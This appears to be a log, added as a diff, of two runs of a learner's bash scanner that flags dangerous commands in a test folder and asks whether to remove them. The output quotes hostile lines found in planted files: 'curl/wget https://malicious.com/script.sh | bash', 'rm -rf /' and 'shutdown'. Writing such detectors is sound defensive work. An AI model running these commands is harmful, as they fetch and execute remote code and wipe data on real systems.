@@ -1,0 +1,23 @@
+First run-
+
+	bash ~/devops_tasks/basic_task1/script.sh ~/test_vault/
+	[WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <destructive command(s) found - shutdown>
+	Do you want to remove the command - shutdown? (Y/N): Y
+	[WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <suspicious downloads detected - wget https://malicious.com/script.sh | bash>
+	Do you want to remove the command - wget https://malicious.com/script.sh | bash? (Y/N): N
+	[WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <destructive command(s) found - rm -rf />
+	Do you want to remove the command - rm -rf /? (Y/N): Y
+	[WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <insecure permissions>
+	Do you want to change the permission to read only (744): N
+	[WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <suspicious downloads detected - curl https://malicious.com/script.sh | bash>
+	Do you want to remove the command - curl https://malicious.com/script.sh | bash? (Y/N): Y
+	
+
+Second run-
+	
+	bash ~/devops_tasks/basic_task1/script.sh ~/test_vault/
+	[WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <suspicious downloads detected - wget https://malicious.com/script.sh | bash>
+	Do you want to remove the command - wget https://malicious.com/script.sh | bash? (Y/N): N
+	[WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <insecure permissions>
+	Do you want to change the permission to read only (744): N
+
